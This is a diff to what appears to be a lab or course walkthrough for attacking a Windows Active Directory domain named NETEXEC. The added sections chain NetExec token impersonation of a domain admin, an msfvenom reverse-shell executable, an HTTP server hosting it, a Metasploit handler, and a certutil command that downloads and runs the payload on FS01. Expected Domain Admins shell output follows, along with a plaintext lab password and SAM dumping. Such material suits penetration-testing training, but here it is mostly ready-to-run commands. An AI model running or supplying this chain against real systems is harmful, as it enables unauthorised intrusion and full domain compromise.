@@ -76,20 +76,42 @@ nxc smb "$FS01IPADDRESS" -u "$FOUND_USERNAME" -p "$FOUND_PASSWORD" --sam
 
 Result: `FSAdmins` is in FS01’s local Administrators group, and `benjaminm` gets `(Pwn3d!)`.
 
-## 6. Lesson 21 checkpoint
+## 6. Lesson 21 — Impersonating an Admin
 
 ```bash
 nxc smb "$FS01IPADDRESS" -u "$FOUND_USERNAME" -p "$FOUND_PASSWORD" --loggedon-users
 nxc smb "$FS01IPADDRESS" -u "$FOUND_USERNAME" -p "$FOUND_PASSWORD" --qwinsta
-nxc smb "$FS01IPADDRESS" -u "$FOUND_USERNAME" -p "$FOUND_PASSWORD" -X 'query user'
+nxc smb "$FS01IPADDRESS" -u "$FOUND_USERNAME" -p "$FOUND_PASSWORD" -M impersonate
+nxc smb "$FS01IPADDRESS" -u "$FOUND_USERNAME" -p "$FOUND_PASSWORD" \
+  -M impersonate -o 'TOKEN=7' 'EXEC=whoami'
 ```
 
-During this run only `NETEXEC\FS01$` was returned. If a future run returns a user with `logon_server: DC01`, that username answers lesson 21. The expected candidate is `johna`, but it was not verified as logged on.
+Live result: `NETEXEC\johna  logon_server: DC01`, RDP session ID 2 from `10.1.91.233`, High-integrity token ID 7, `whoami` → `netexec\johna`. Answer: **`johna`**.
 
-## 7. Optional BloodHound/ADCS checks
+If no session is present, the LSA dump still exposes `johna`’s cached `DCC2`; do not claim impersonation until a token actually appears. `--impersonate johna` is not valid in NetExec 1.6.0 — use `-M impersonate` or `-M schtask_as -o USER=johna CMD=whoami`.
+
+## 7. Lessons 22–26 — Payload, listener, hosting, callback
 
 ```bash
-certipy find -u 'johnh' -p 'plzsubscribe' -dc-ip "$DC01IPADDRESS" -vulnerable -stdout
+# Terminal 1: generate and host payload
+msfvenom -p windows/x64/shell_reverse_tcp LHOST="$KALIIPADDRESS" LPORT=4444 -f exe -o /tmp/hal-shell.exe
+python3 -m http.server 8080 --directory /tmp
+
+# Terminal 2: handler (see evidence/06-continuation/handler.rc for a scripted version)
+msfconsole -q -r /tmp/hal-handler2.rc
+
+# Terminal 3: trigger as johna via token ID 7
+nxc smb "$FS01IPADDRESS" -u "$FOUND_USERNAME" -p "$FOUND_PASSWORD" \
+  -M impersonate -o 'TOKEN=7' \
+  'EXEC=cmd.exe /c certutil -urlcache -split -f http://10.200.154.2:8080/hal-shell.exe C:\Windows\Temp\hal-shell.exe & C:\Windows\Temp\hal-shell.exe'
+```
+
+Expected proof: `Command shell session 1 opened (10.200.154.2:4444 -> 10.1.131.22:...)`, `whoami` = `netexec\johna`, `hostname` = `fs01`, groups include `NETEXEC\Domain Admins` and `BUILTIN\Administrators`. Clean up `C:\Windows\Temp\hal-shell.exe` after capturing proof.
+
+## 8. Optional BloodHound/ADCS checks
+
+```bash
+certipy-ad find -u 'johnh' -p 'plzsubscribe' -dc-ip "$DC01IPADDRESS" -vulnerable -stdout
 ```
 
 Only report ESC findings that Certipy actually returns. The existing BloodHound ZIP shows 33 templates and one CA but no confirmed ESC path.
